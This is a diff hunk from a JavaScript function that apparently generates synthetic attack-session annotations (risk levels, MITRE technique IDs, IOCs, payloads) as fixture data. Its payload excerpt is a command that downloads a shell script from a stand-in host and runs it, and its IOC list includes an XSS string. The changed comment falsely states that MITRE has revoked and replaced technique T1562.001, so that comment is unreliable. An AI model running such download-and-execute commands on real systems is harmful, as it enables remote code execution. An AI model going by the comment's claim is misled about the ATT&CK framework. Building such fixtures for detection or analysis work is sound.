@@ -997,7 +997,7 @@ function annotate() {
     Summary: { low: "Automated probe, nothing was run.", medium: "Looked around the system after logging in.", high: "Fetched and started a script, then tried to keep access." }[risk],
     Intent: pick(["reconnaissance", "malware delivery", "credential access"]),
     Risk: risk,
-    // T1562.001 is one that MITRE has retired, as models still name it.
+    // T1562.001 is one that MITRE has revoked and replaced, as models still name it.
     Techniques: skew([["T1059.004", "T1105"], ["T1082", "T1033"], ["T1110"], ["T1078", "T1083"], ["T1053.003", "T1098.004"], ["T1190"], ["T1496"], ["T1003.008"], ["T1562.001"], ["AML.T0051"]], 1.2),
     IOCs: ["hxxp://files[.]example[.]net/x.sh", "<img src=x onerror=alert(1)>"],
     Payloads: risk === "high" ? [{ Encoding: "base64", Excerpt: "wget http://files.example.net/x.sh\u0007\nsh x.sh", Explanation: "Downloads a script and runs it." }] : [],
